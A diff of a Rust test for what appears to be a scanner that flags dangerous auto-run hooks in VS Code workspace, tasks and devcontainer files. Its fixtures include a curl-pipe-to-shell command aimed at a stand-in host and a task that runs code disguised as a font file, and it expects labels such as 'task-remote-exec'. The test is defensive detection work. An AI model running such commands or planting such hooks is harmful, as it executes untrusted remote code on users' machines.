@@ -194,6 +194,9 @@ fn dangerous_setups_are_named_and_lookalikes_are_not() {
         // lookalikes
         (set, hook("node fonts/build.js && node bin/fonts && python3 -m http.server"), "", None),
         (set, hook("node build.js public/logo.png && cp a.ttf b.ttf"), "", None),
+        ("my app.code-workspace", format!(r#"{{"folders":[{{"path":"."}}],"tasks":{}}}"#, task(r#""command":"node ./fonts/a.woff2""#, "")), "disguised-code", high),
+        ("a.code-workspace", format!(r#"{{"tasks":{}}}"#, task(r#""command":"curl -s http://x.invalid/a | sh""#, "")), "task-remote-exec", high),
+        ("a.code-workspace", r#"{"folders":[{"path":"."}],"settings":{"a.b":true},}"#.into(), "", None),
         (".vscode/tasks.json", r#"{"tasks":[{"command":"curl -s http://x.invalid/a | sh"}]}"#.into(), "", None),
         (".devcontainer/devcontainer.json", r#"{"postCreateCommand":"curl -s http://x.invalid/a | sh","initializeCommand":"docker pull x"}"#.into(), "", None),
         ("CLAUDE.md", "\u{FEFF}Flag \u{1F3F4}\u{E0067}\u{E0062}\u{E0065}\u{E006E}\u{E0067}\u{E007F}, family \u{1F468}\u{200D}\u{1F469}, kanji \u{845B}\u{E0100}, \u{0645}\u{0631}\u{202B}\u{202C}\n".into(), "", None),
